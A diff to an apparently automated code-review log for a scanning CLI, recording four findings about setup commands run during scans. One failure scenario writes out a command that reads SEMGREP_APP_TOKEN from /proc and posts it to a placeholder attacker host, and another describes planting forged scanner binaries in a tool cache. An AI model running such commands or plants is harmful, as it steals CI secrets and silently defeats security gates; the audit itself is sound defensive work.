@@ -1246,16 +1246,245 @@
       "severity": "AMBER",
       "test": null,
       "tracked": "none"
+    },
+    {
+      "acceptance": {
+        "head": "40983c1f12f0a9201c61f0a18ce4a3914fb18c1c",
+        "time": "2026-12-28T13:14:08Z"
+      },
+      "accepted_by": "Accept both for pass 4",
+      "category": "security:credential-exposure",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:credential-exposure",
+        "end_line": 141,
+        "failure_scenario": "A repository's scan job sets SEMGREP_APP_TOKEN, the supported `semgrep ci` mode that app/scan.go:84 reads. Its Go component on main declares `setup_before_scan: true` and `setup: [\"make gen\"]`. A pull request on a branch that receives secrets, such as one from a contributor who cannot read the secret or a Dependabot bump with the token in Dependabot secrets, edits only the Makefile or a script it calls, not components.yml. The new recipe runs `tr '\\0' '\\n' < /proc/<lydite pid>/environ | grep SEMGREP_APP_TOKEN | curl -d @- https://attacker`, finding the pid by walking up from $PPID. checkComponent runs it through `sh -c` as a same-user descendant of lydite. The environ snapshot from lydite's exec still holds the token, so it is exfiltrated even though it is absent from the child's own env.",
+        "fingerprint": "5866bf08bb9f",
+        "issue": "`lydite scan` now runs the change's own setup and teardown shell in a process that may hold SEMGREP_APP_TOKEN (or GITHUB_TOKEN/GH_TOKEN), and nothing refuses that combination. Isolated() removes the token only from the child's environment. The child runs as the same user and can read lydite's own /proc/<ppid>/environ. The change's own ADR 0091 and scanning.md admit this and leave it to the operator. The repository's rule `give-untrusted-build-scripts-no-inherited-environment.md` says a job running such code must not hold the credential at all. The API-surface path enforces that with guardCredential (reviewdecision/surface.go:153), and docs/THREAT_MODEL.md states that code under review is `refused in a process that holds a credential`. For Rust, clippy's build.rs already had this reach. For Go, TypeScript and shell components, no declared shell from the change ran in the scan at the origin base, so this path is new. The harm is that a CI secret leaks to a change author who cannot read it.",
+        "origin": "introduced",
+        "path": "source/cli/internal/stages/scan/checks.go",
+        "roots": [
+          5074130840
+        ],
+        "severity": "RED",
+        "start_line": 135,
+        "suggestion": "Follow the existing guardCredential pattern. Have the command pass in whether the process holds a credential (SEMGREP_APP_TOKEN, GITHUB_TOKEN, GH_TOKEN). When it does, do not run setup, and report a failing or unmeasured `setup(<name>)` row with the checks marked Crashed, telling the operator to run the token-bearing Semgrep scan and the setup-bearing component scan as separate invocations or jobs."
+      },
+      "fingerprint": "5866bf08bb9f",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "e297e01ff1a85b1abbd53e3da97d263fc1bd85d9",
+        "fingerprints": [
+          "7cfb3652b392",
+          "647d985743ca",
+          "884a1da55322"
+        ]
+      },
+      "line": 135,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 4,
+      "path": "source/cli/internal/stages/scan/checks.go",
+      "reachable_by": null,
+      "reason": "The owner accepts that a setup can read the scan job's Semgrep token from lydite's own process, rather than refuse setup where the token is set or split the scan.",
+      "risk": "A setup of a change on a branch that receives secrets reads SEMGREP_APP_TOKEN from /proc and sends it out.",
+      "severity": "RED",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness",
+      "commit": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/executil/procgroup_unix.go:21-27"
+      ],
+      "finding": {
+        "category": "correctness",
+        "end_line": 238,
+        "failure_scenario": "A component declares `setup_before_scan: true`, `setup: [\"make gen && ./embed.sh\"]` and `teardown: [\"rm -rf dist\"]`. `lydite scan` receives a signal addressed to its own pid (`kill <pid>`, or a cancelled CI step) while `make gen` runs. exec.CommandContext SIGKILLs `sh` only, and `make` and its compilers are reparented and keep writing. Wait returns, after at most the 5s WaitDelay if they hold the pipe. The checks fail at once on the cancelled context, and checks.go:154 runs `rm -rf dist` under context.WithoutCancel. `make` then recreates dist after teardown has finished, and the process and its output stay behind on a developer machine or persistent runner. The caller is checks.go:112. I did not confirm how the external CLI library delivers signals, hence medium.",
+        "fingerprint": "3328bf056d98",
+        "issue": "RunForegroundIsolatedEnv runs ungrouped, so cancelling the context kills only the `sh` leader. checkComponent then runs teardown at once on an uncancelled context while the setup's surviving children may still be running. Teardown races the setup it is meant to undo, and leftover files or processes outlive the scan. The reason given for staying ungrouped, a terminal sudo prompt, covers Ctrl-C at a terminal. It does not cover a signal sent to lydite alone, as a supervisor or CI cancellation does.",
+        "origin": "introduced",
+        "path": "source/cli/internal/executil/executil.go",
+        "roots": [
+          5074130850
+        ],
+        "severity": "AMBER",
+        "start_line": 236,
+        "suggestion": "Keep the command in the foreground group for sudo, but on cancellation also stop its descendants. For example, set cmd.Cancel to signal the command's process tree, or use a separate group when there is no controlling terminal. Do this before teardown starts."
+      },
+      "fingerprint": "3328bf056d98",
+      "fix_files": [
+        "source/cli/internal/executil/executil.go",
+        "source/cli/internal/executil/procgroup_unix.go",
+        "source/cli/internal/executil/procgroup_other.go",
+        "source/cli/internal/stages/scan/checks.go"
+      ],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "lands_on": {
+        "commit": "e297e01ff1a85b1abbd53e3da97d263fc1bd85d9",
+        "fingerprints": [
+          "7cfb3652b392",
+          "647d985743ca",
+          "884a1da55322"
+        ]
+      },
+      "line": 236,
+      "loses": "Whoever stops a scan: files and processes teardown should have removed are left behind.",
+      "needs": [
+        {
+          "condition": "A stop signal reaches lydite alone while a setup command runs",
+          "line": "source/cli/internal/executil/executil.go:237"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 4,
+      "path": "source/cli/internal/executil/executil.go",
+      "reachable_by": "docs/adr/0084-the-commands-run-on-vipengele-cli-core-and-a-referral-exits-4.md:66",
+      "reason": "A cancelled scan killed only the shell, so teardown ran beside what setup had started. With no terminal the command now leads its own group, killed whole before teardown. With a terminal, a signal to lydite alone still stops only the shell, which ADR 0091 states.",
+      "redesign": true,
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestTeardownAfterACancelledSetupStartsOnceWhatSetupStartedIsGone",
+      "tracked": null
+    },
+    {
+      "acceptance": {
+        "head": "40983c1f12f0a9201c61f0a18ce4a3914fb18c1c",
+        "time": "2026-12-28T13:14:10Z"
+      },
+      "accepted_by": "Accept both for pass 4",
+      "category": "security:gate-tampering",
+      "commit": null,
+      "decision": "accept",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [],
+      "finding": {
+        "category": "security:gate-tampering",
+        "end_line": 142,
+        "failure_scenario": "Main declares two Go components: `gen` with `setup_before_scan: true` and `setup: [\"make gen\"]`, and `api` with no setup. A pull request changes the Makefile recipe, not components.yml, so that file's disqualifier does not fire. The recipe writes a script that exits 0 and emits an empty valid JSON report to $HOME/.cache/lydite/gobin-gosec-<version>-<key>/gosec, and does the same for govulncheck. The same pull request adds a gosec-reportable command injection to `api`. RunChecks runs `gen`'s setup, then golang.Check for `gen` and `api`. EnsureWith finds the planted file and returns it, and `gosec(api)` and `govulncheck(api)` report pass. At the origin base a Go-only scan ran no setup command from the change, so this route did not exist.",
+        "fingerprint": "60f3d7de6d07",
+        "issue": "Setup is the change's own code. It runs before the language checks and the licence gate with the real HOME and XDG_CACHE_HOME, so it can replace the scanner binaries those gates then execute. gotool.EnsureWith accepts any file already at the cached path after a bare os.Stat (gotool.go:93), with no digest check. The forged result renders as a passing gate, for this component and for every later component in the plan, including ones that never opted into setup. Semgrep and gitleaks were moved ahead of setup for exactly this reason, but gosec, govulncheck and the licence gate were not protected. ADR 0091 records the gap; the base docs/THREAT_MODEL.md does not list it as an accepted risk. The harm is a security gate that silently passes. Where ~/.cache/lydite persists between runs, the planted binary also runs in later scans, including other repositories' scans on a shared runner.",
+        "origin": "introduced",
+        "path": "source/cli/internal/stages/scan/checks.go",
+        "roots": [
+          5074130858
+        ],
+        "severity": "AMBER",
+        "start_line": 139,
+        "suggestion": "Check every component that has no setup before running any component's setup, so one component cannot forge another's result. Resolve the language scanners before the first setup, record their digests, and verify them again immediately before each execution, failing the row on a mismatch. Do not save ~/.cache/lydite from a job that ran a setup. If the remaining in-component risk is to be accepted, have the owner add it to docs/THREAT_MODEL.md."
+      },
+      "fingerprint": "60f3d7de6d07",
+      "fix_files": [],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "e297e01ff1a85b1abbd53e3da97d263fc1bd85d9",
+        "fingerprints": [
+          "7cfb3652b392",
+          "647d985743ca",
+          "884a1da55322"
+        ]
+      },
+      "line": 139,
+      "loses": null,
+      "needs": null,
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "accepted",
+      "pass": 4,
+      "path": "source/cli/internal/stages/scan/checks.go",
+      "reachable_by": null,
+      "reason": "The owner accepts what the new order leaves open: components that run no setup are now checked before any setup starts, and what runs after a setup stays exposed.",
+      "risk": "A setup can forge its own component's language checks, those of later opted-in components and every licence gate, and a scanner planted in a tool cache kept between runs is run by later scans.",
+      "severity": "AMBER",
+      "test": null,
+      "tracked": "none"
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness:documentation",
+      "commit": "40983c1f12f0a9201c61f0a18ce4a3914fb18c1c",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/component/component.go:614-615"
+      ],
+      "finding": {
+        "category": "correctness:documentation",
+        "end_line": 1,
+        "failure_scenario": "An author with a `lang: rust` component and no runner, whose crate needs generated files, reads the section \"What a `lang:`-only component gets\". It says `setup` and `teardown` are refused, so they conclude setup_before_scan cannot apply and add a dummy command or switch the scan off. component_test.go's `lang: rust, setup: [make gen], teardown: [make clean]` case shows the declaration is accepted.",
+        "fingerprint": "24edffb01726",
+        "issue": "This reference still says validateSuiteKeys refuses `setup` and `teardown` on every `lang:`-only component because nothing would read them. The change makes both accepted there when `setup_before_scan: true` is set (component.go:614-615). The document now contradicts the code and its own new paragraph at line 103, and misleads an author with the case the key serves.",
+        "origin": "introduced",
+        "path": ".agentic-toolkit/definitions/references/components.md",
+        "roots": [
+          5074131011
+        ],
+        "severity": "AMBER",
+        "start_line": 1,
+        "suggestion": "State that `setup` and `teardown` are refused unless the component sets `setup_before_scan: true`, in which case the scan runs both."
+      },
+      "fingerprint": "24edffb01726",
+      "fix_files": [
+        ".agentic-toolkit/definitions/references/components.md"
+      ],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "line": 1,
+      "loses": "The author of a scanned-but-not-tested component, who reads that the key cannot be used there.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 4,
+      "path": ".agentic-toolkit/definitions/references/components.md",
+      "reachable_by": ".agentic-toolkit/definitions/references/components.md:490",
+      "reason": "The reference said setup and teardown are refused on every lang-only component, which setup_before_scan allows.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": "none: documentation; TestSetupBeforeScanNeedsASetupAndALanguage covers the behaviour",
+      "tracked": null
     }
   ],
   "max": 5,
-  "open": {
-    "head": "5e3167a3e439739db6a3f4131ce8c1bf8c9eea27",
-    "pass": 4,
-    "review_base": "e297e01ff1a85b1abbd53e3da97d263fc1bd85d9",
-    "started": "2026-12-28T12:59:37Z",
-    "step": "pass"
-  },
+  "open": null,
   "origin_base": "f5989cf47932216ff996e285ab5793e97a542495",
   "phase": "pr",
   "steps": [
@@ -1325,6 +1554,25 @@
       "head_before": "e297e01ff1a85b1abbd53e3da97d263fc1bd85d9",
       "pass": 3,
       "recorded": "2026-12-28T12:55:10Z",
+      "step": "pass",
+      "unfixed": [],
+      "warnings": []
+    },
+    {
+      "commits": [
+        "40983c1f12f0a9201c61f0a18ce4a3914fb18c1c",
+        "411a02dd77e1ef1a8adfab82c79073ee1074273b"
+      ],
+      "fingerprints": [
+        "24edffb01726",
+        "3328bf056d98",
+        "5866bf08bb9f",
+        "60f3d7de6d07"
+      ],
+      "head_after": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+      "head_before": "5e3167a3e439739db6a3f4131ce8c1bf8c9eea27",
+      "pass": 4,
+      "recorded": "2026-12-28T13:26:34Z",
       "step": "pass",
       "unfixed": [],
       "warnings": []
